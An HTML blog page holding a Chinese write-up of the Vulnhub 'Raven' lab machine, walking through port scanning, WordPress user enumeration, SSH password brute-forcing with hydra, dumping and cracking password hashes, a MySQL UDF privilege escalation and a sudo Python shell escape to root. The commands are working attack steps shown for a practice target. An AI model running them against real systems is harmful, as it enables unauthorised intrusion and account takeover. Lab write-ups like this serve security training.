@@ -1,0 +1,430 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="思路 拿到靶机，端口扫描 80端口，查找WEB漏洞 wordpress框架，枚举、爆破、搜cve 22端口，ssh爆破 mysql服务，爆破、拖库、UDF提权 拿到hash，john爆破 sudo -l，root执行后逃逸提权">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Vulnhub Challenging: Raven">
+<meta property="og:url" content="https://owefsad.github.io/Vulnhub-Challenging-Raven.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="思路 拿到靶机，端口扫描 80端口，查找WEB漏洞 wordpress框架，枚举、爆破、搜cve 22端口，ssh爆破 mysql服务，爆破、拖库、UDF提权 拿到hash，john爆破 sudo -l，root执行后逃逸提权">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://i1.bvimg.com/671004/811f2f53af482938.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/ae573c28a23defa1.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/17d4c06d3229bd74.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/c431b8306304db05.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/e12109195e0c000f.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/fdab805f9a32038e.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/b2c89bbfdc5f84f9.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/1b2167602e4efc0f.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/872511302b76108c.png">
+<meta property="og:image" content="http://i1.bvimg.com/671004/98579fede17c3d4a.png">
+<meta property="article:published_time" content="2019-03-05T14:00:00.000Z">
+<meta property="article:modified_time" content="2026-09-21T15:10:32.978Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="privilege_escalation">
+<meta property="article:tag" content="wordpress">
+<meta property="article:tag" content="ssh">
+<meta property="article:tag" content="udf">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://i1.bvimg.com/671004/811f2f53af482938.png">
+
+
+<link rel="canonical" href="https://owefsad.github.io/Vulnhub-Challenging-Raven.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/Vulnhub-Challenging-Raven.html","path":"Vulnhub-Challenging-Raven.html","title":"Vulnhub Challenging: Raven"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>Vulnhub Challenging: Raven | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%80%9D%E8%B7%AF"><span class="nav-number">1.</span> <span class="nav-text">思路</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E7%AB%AF%E5%8F%A3%E6%89%AB%E6%8F%8F"><span class="nav-number">2.</span> <span class="nav-text">端口扫描</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#80%E7%AB%AF%E5%8F%A3"><span class="nav-number">3.</span> <span class="nav-text">80端口</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#ssh%E7%88%86%E7%A0%B4"><span class="nav-number">4.</span> <span class="nav-text">ssh爆破</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E8%BF%9Bshell-%E6%90%9C%E4%BF%A1%E6%81%AF"><span class="nav-number">5.</span> <span class="nav-text">进shell, 搜信息</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#mysql%E6%9C%8D%E5%8A%A1-%E8%AF%BB%E5%BA%93-udf%E6%8F%90%E6%9D%83"><span class="nav-number">6.</span> <span class="nav-text">mysql服务, 读库, udf提权</span></a><ol class="nav-child"><li class="nav-item nav-level-4"><a class="nav-link" href="#%E8%AF%BB%E5%BA%93-%E7%A0%B4%E8%A7%A3hash"><span class="nav-number">6.1.</span> <span class="nav-text">读库, 破解hash</span></a></li><li class="nav-item nav-level-4"><a class="nav-link" href="#udf%E6%8F%90%E6%9D%83"><span class="nav-number">6.2.</span> <span class="nav-text">udf提权</span></a></li></ol></li><li class="nav-item nav-level-3"><a class="nav-link" href="#sudoers%E6%96%87%E4%BB%B6%E9%85%8D%E7%BD%AE%E6%9C%89%E8%AF%AF%E5%AF%BC%E8%87%B4%E6%8F%90%E6%9D%83"><span class="nav-number">7.</span> <span class="nav-text">sudoers文件配置有误导致提权</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%8B%BF%E5%88%B03%E4%B8%AAflag"><span class="nav-number">8.</span> <span class="nav-text">拿到3个flag</span></a></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/Vulnhub-Challenging-Raven.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="Vulnhub Challenging: Raven | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          Vulnhub Challenging: Raven
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-03-05 22:00:00" itemprop="dateCreated datePublished" datetime="2019-03-05T22:00:00+08:00">2019-03-05</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><h3 id="思路"><a href="#思路" class="headerlink" title="思路"></a>思路</h3><ul>
+<li>拿到靶机，端口扫描</li>
+<li>80端口，查找WEB漏洞</li>
+<li>wordpress框架，枚举、爆破、搜cve</li>
+<li>22端口，ssh爆破</li>
+<li>mysql服务，爆破、拖库、UDF提权</li>
+<li>拿到hash，john爆破</li>
+<li>sudo -l，root执行后逃逸提权</li>
+</ul>
+<span id="more"></span>
+
+<h3 id="端口扫描"><a href="#端口扫描" class="headerlink" title="端口扫描"></a>端口扫描</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ nmap -sS -A -p- 10.129.10.32</span><br></pre></td></tr></table></figure>
+
+<p><img src="http://i1.bvimg.com/671004/811f2f53af482938.png" alt="端口扫描结果"><br>发现22、80、111三个端口,111端口中的rpcbind和status服务都不可利用,直接放弃; 22端口无直接漏洞,待定; 矛头指向80端口.</p>
+<h3 id="80端口"><a href="#80端口" class="headerlink" title="80端口"></a>80端口</h3><p>使用浏览器访问80端口, 发现wordpress目录和flag1; 用<code>dirb</code>扫目录,发现<code>/wordpress/wp-content</code>、<code>wordpress/wp-admin</code>、<code>wordpress/include</code>目录;<br>开启<code>wpscan</code>枚举用户</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ wpscan --url http://10.129.10.32/wordpress --wp-content-dir wp-content --enumerate u</span><br></pre></td></tr></table></figure>
+
+<p><img src="http://i1.bvimg.com/671004/ae573c28a23defa1.png" alt="wpscan"></p>
+<p>枚举之后发现两个用户：michael、steven. 查找wordpress登陆接口无果，决定用两个账号爆破ssh.</p>
+<h3 id="ssh爆破"><a href="#ssh爆破" class="headerlink" title="ssh爆破"></a>ssh爆破</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ hydra -l michael -P /usr/share/wordlists/rockyou.txt -e nsr ssh://10.129.10.32</span><br></pre></td></tr></table></figure>
+<p>发现密码：michael, steven账户爆破30分钟未果, 于是放弃.</p>
+<h3 id="进shell-搜信息"><a href="#进shell-搜信息" class="headerlink" title="进shell, 搜信息"></a>进shell, 搜信息</h3><p>进入shell后, 直接上传linux枚举脚本：LinEnum.sh 查看是否有可利用的地方</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">chmod</span> +x LinEnum.sh</span><br><span class="line">$ ./LinEnum.sh</span><br></pre></td></tr></table></figure>
+
+<p>内核3.16.0, 无提权漏洞; 操作系统debian 8, 无提权漏洞; michael无可用sudo执行的命令; crontab无用户自定义文件; 发现mysql服务且以root权限启动, 列入首要考虑范围; 其他文件、服务均无明显问题, 遂尝试mysql; 由于存在WEB站点, 因此到站点目录下搜索配置文件, 发现wp-config.php文件, 内容如下:<br><img src="http://i1.bvimg.com/671004/17d4c06d3229bd74.png" alt="wp-content.php"><br>发现mysql数据库密码: <code>R@v3nSecurity</code></p>
+<h3 id="mysql服务-读库-udf提权"><a href="#mysql服务-读库-udf提权" class="headerlink" title="mysql服务, 读库, udf提权"></a>mysql服务, 读库, udf提权</h3><h4 id="读库-破解hash"><a href="#读库-破解hash" class="headerlink" title="读库, 破解hash"></a>读库, 破解hash</h4><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mysql&gt; show databases;</span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/c431b8306304db05.png" alt="show databases"></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mysql&gt; show tables;</span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/e12109195e0c000f.png" alt="show tables"></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mysql&gt; <span class="keyword">select</span> * from wp_users;</span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/fdab805f9a32038e.png" alt="wp_users data"><br>发现michael、steven用户的密码哈希值, 用john爆破</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">$ vim hash.txt <span class="comment">#复制steven的密码哈希到文件中</span></span><br><span class="line">$ john hash.txt</span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/b2c89bbfdc5f84f9.png" alt="Markdown"></p>
+<h4 id="udf提权"><a href="#udf提权" class="headerlink" title="udf提权"></a>udf提权</h4><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 查看mysql插件地址</span></span><br><span class="line">mysql&gt; <span class="keyword">select</span> @@plugin_dir;</span><br><span class="line"></span><br><span class="line"><span class="comment"># 上传udf.so文件到plugin_dir目录中</span></span><br><span class="line">mysql&gt; create table a (cmd LONGBLOB);</span><br><span class="line">mysql&gt; insert into a (cmd) values (hex(load_file(<span class="string">&#x27;/tmp/udf.so&#x27;</span>)));</span><br><span class="line">mysql&gt; SELECT unhex(cmd) FROM a INTO DUMPFILE <span class="string">&#x27;/usr/lib/mysql/plugin/udf.so&#x27;</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment"># 创建函数sys_eval</span></span><br><span class="line">mysql&gt;  CREATE FUNCTION sys_eval RETURNS STRING SONAME <span class="string">&#x27;udf.so&#x27;</span>;</span><br><span class="line"></span><br><span class="line"><span class="comment"># 判断权限</span></span><br><span class="line">mysql&gt; <span class="keyword">select</span> sys_eval(<span class="string">&#x27;id&#x27;</span>);</span><br></pre></td></tr></table></figure>
+<p><img src="http://i1.bvimg.com/671004/1b2167602e4efc0f.png" alt="Markdown"></p>
+<p>修改root密码，拿权限</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mysql&gt; <span class="keyword">select</span> sys_eval(<span class="string">&#x27;(echo &quot;xxxxxxxx&quot;;sleep 1;echo &quot;xxxxxxxx&quot;)|passwd &gt; /dev/null&#x27;</span>);</span><br></pre></td></tr></table></figure>
+
+<h3 id="sudoers文件配置有误导致提权"><a href="#sudoers文件配置有误导致提权" class="headerlink" title="sudoers文件配置有误导致提权"></a>sudoers文件配置有误导致提权</h3><p>shell下登陆steven账户, 运行LinEnum.sh后发现可用sudo执行python命令</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">$ <span class="built_in">sudo</span> /bin/usr/python</span><br><span class="line"><span class="comment"># 直接修改root密码</span></span><br><span class="line">&gt;&gt;&gt; import os</span><br><span class="line">&gt;&gt;&gt; os.system(<span class="string">&#x27;(echo &quot;xxxxxxxx&quot;;sleep 1;echo &quot;xxxxxxxx&quot;)|passwd &gt; /dev/null&#x27;</span>)</span><br><span class="line"><span class="comment"># 通过pty运行子程序bash</span></span><br><span class="line">&gt;&gt;&gt; import pty</span><br><span class="line">&gt;&gt;&gt; pty.spawn(<span class="string">&quot;bash&quot;</span>)</span><br></pre></td></tr></table></figure>
+
+<h3 id="拿到3个flag"><a href="#拿到3个flag" class="headerlink" title="拿到3个flag"></a>拿到3个flag</h3><p>靶机说明中表示有4个flag, 但是查看root目录中.bash_history后发现某人执行了命令<code>mv flag3.txt flag4.txt</code>, 因此未发现flag3<br><img src="http://i1.bvimg.com/671004/872511302b76108c.png" alt="Markdown"><br><img src="http://i1.bvimg.com/671004/98579fede17c3d4a.png" alt="Markdown"></p>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/privilege-escalation/" rel="tag"># privilege_escalation</a>
+              <a href="/tags/wordpress/" rel="tag"># wordpress</a>
+              <a href="/tags/ssh/" rel="tag"># ssh</a>
+              <a href="/tags/udf/" rel="tag"># udf</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/cve-2014-0160-%E5%BF%83%E8%84%8F%E6%BB%B4%E8%A1%80%E6%BC%8F%E6%B4%9E%E5%88%86%E6%9E%90.html" rel="prev" title="Cve_2014_0160_心脏滴血漏洞分析">
+                  <i class="fa fa-angle-left"></i> Cve_2014_0160_心脏滴血漏洞分析
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/dirb%E6%9C%80%E4%BD%B3%E5%AE%9E%E8%B7%B5.html" rel="next" title="Dirb实战">
+                  Dirb实战 <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
